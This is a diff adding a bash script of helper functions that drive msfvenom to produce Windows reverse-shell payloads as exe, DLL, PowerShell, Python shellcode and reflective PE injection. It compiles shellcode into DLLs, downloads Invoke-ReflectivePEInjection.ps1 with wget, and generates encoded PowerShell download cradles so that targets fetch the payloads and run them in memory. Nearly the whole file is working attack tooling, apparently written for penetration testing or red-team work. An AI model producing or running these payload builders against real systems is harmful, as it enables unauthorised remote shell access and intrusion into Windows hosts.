@@ -1,0 +1,153 @@
+#!/bin/bash
+SCRIPTDIR=$(dirname "${BASH_SOURCE[0]}")
+source $SCRIPTDIR/metasploit.sh
+
+get_meterpreter_reverse_shell() {
+    prepare_msfvenom
+    if [[ -z $payload_format ]]; then
+        payload_format="exe"
+    fi
+    if [[ -z $payload_output ]]; then
+        payload_output="payload.exe"
+    fi
+    if [[ -z $target_arch ]]; then
+        target_arch="x64"
+    fi
+    local cmd="msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f $payload_format -o $payload_output"
+    echo "$cmd"
+    eval "$cmd"
+    if [[ $payload_format == "exe" ]]; then
+        generate_windows_download "$payload_output" "C:\\Windows\\Temp\\$payload_output"
+    fi
+}
+
+get_ps1_reverse_shell() {
+    prepare_msfvenom
+    if [[ -z $payload_output ]]; then
+        payload_output="shell.txt"
+    fi
+    msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f ps1 -o $payload_output >> $trail_log
+    local payload=$(cat $payload_output)
+    cp $SCRIPTDIR/../ps1/msfvenom_runner.ps1 .
+    payload=$(escape_sed "$payload")
+    sed -i -E 's/\{payload\}/'"$payload"'/g' msfvenom_runner.ps1    
+    generate_iwr_cradle "msfvenom_runner.ps1"
+}
+
+get_dll_shellcode_reverse_shell() {
+    prepare_msfvenom
+    if [[ -z $payload_output ]]; then
+        payload_output="shell.c.txt"
+    fi
+    if [[ -z $target_output ]]; then
+        target_output="run_windows_dll_shellcode.dll"
+    fi
+    cp $SCRIPTDIR/../c/run_windows_dll_shellcode.c .
+    msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f c -o $payload_output >> $trail_log
+    payload=$(cat $payload_output)
+    payload=$(escape_sed "$payload")
+    sed -i -E 's/\{payload\}/'"$payload"'/g' run_windows_dll_shellcode.c
+    x86_64-w64-mingw32-gcc -shared -o "$target_output" run_windows_dll_shellcode.c
+    generate_windows_download "$target_output" "C:\\Windows\\Temp\\$target_output"
+}
+
+
+get_msfrunner_reverse_shell() {
+    if [[ ! -z $InjectionMethod ]] &&  [[ $InjectionMethod == "DllInjection" ]]; then
+        create_injection_payload_dll
+    else
+        create_injection_payload_shellcode
+    fi
+    if [[ -f $target_zip_file ]]; then
+        unzip -o $target_zip_file
+    fi
+    if [[ -f $target_build_dir/$target_src_dir.exe ]]; then
+        generate_windows_download "$target_build_dir\\$target_src_dir.exe" "C:\\Windows\\Temp\\$target_src_dir.exe"
+    fi
+    echo "c:\\Windows\\Temp\\$target_src_dir.exe"
+}
+
+
+get_reverse_shell_reflective_pe_injection() {
+    local url="https://raw.githubusercontent.com/charnim/Invoke-ReflectivePEInjection.ps1/refs/heads/main/Invoke-ReflectivePEInjection.ps1"
+    if [[ ! -f Invoke-ReflectivePEInjection.ps1 ]]; then
+        wget -q -O Invoke-ReflectivePEInjection.ps1 $url
+    fi
+    cp $SCRIPTDIR/../ps1/reflective_dll_injection.ps1 .
+    if [[ -z $payload_file ]]; then
+        echo "Payload file not provided. Please set the payload_file variable before calling get_reverse_shell_reflective_pe_injection."
+        return 1
+    fi
+    sed -i -E "s/\{http_ip\}/$http_ip/g" reflective_dll_injection.ps1
+    sed -i -E "s/\{http_port\}/$http_port/g" reflective_dll_injection.ps1
+    sed -i -E "s/\{payload_file\}/$payload_file/g" reflective_dll_injection.ps1
+    cmd=$(generate_iwr_cradle "reflective_dll_injection.ps1")
+    echo "$cmd"
+    encode_powershell "$cmd"
+    
+}
+
+get_msfvenom_reverse_shell_reflective_pe_injection() {
+    prepare_msfvenom
+    if [[ -z $payload_output ]]; then
+        payload_output="shell.dll"
+    fi
+    if [[ -z $target_arch ]]; then
+        target_arch="x64"
+    fi
+    msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f dll -o $payload_output >> $trail_log
+    payload_file=$payload_output
+    get_reverse_shell_reflective_pe_injection
+}
+
+get_python_shellcode_reverse_shell() {
+    prepare_msfvenom
+    if [[ -z $payload_output ]]; then
+        payload_output="shell.py"
+    fi
+    cp $SCRIPTDIR/../python/reverse_shell_shellcode.py .
+    msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f py -o $payload_output >> $trail_log
+    payload=$(cat $payload_output)
+    payload=$(escape_sed "$payload")
+    sed -i -E 's/\{payload\}/'"$payload"'/g' reverse_shell_shellcode.py
+    generate_windows_download "reverse_shell_shellcode.py"
+    echo "python reverse_shell_shellcode.py"
+}
+
+get_powershell_reverse_shell_shellcode_cmd() {
+    prepare_msfvenom
+    if [[ -z $payload_output ]]; then
+        payload_output="shell.ps1"
+    fi
+    msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f psh-cmd -o $payload_output >> $trail_log
+    cmd=$(cat $payload_output | sed -E 's/.*powershell\.exe/cmd\.exe \/C powershell\.exe/g')
+}
+
+get_powershell_in_memory_shell() {
+
+    if [[ -z $host_port ]]; then
+        host_port=4444  # Default reverse shell port
+    fi
+    if [[ -z $host_ip ]]; then
+        host_ip=$(get_host_ip)
+    fi
+    if [[ -z $payload_type ]]; then
+        payload_type="windows/x64/shell_reverse_tcp"
+    fi
+    msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f psh-reflection -o payload.ps1 >> $trail_log
+    cmd=$(cat payload.ps1)
+    cmd=$(encode_powershell "$cmd")
+    echo "$cmd"
+}
+
+
+get_powershell_reflection_shellcode() {
+
+    cp $SCRIPTDIR/../ps1/reflection_shellcode_runner.ps1 .
+    msfvenom -p windows/x64/shell_reverse_tcp LHOST=$host_ip LPORT=$host_port -f ps1 -o shellcode.txt
+    payload=$(cat shellcode.txt)
+    sed -i -E 's/\{payload\}/'"$payload"'/g' reflection_shellcode_runner.ps1
+    cmd=$(generate_iwr_cradle "reflection_shellcode_runner.ps1")
+    echo "$cmd"
+
+}
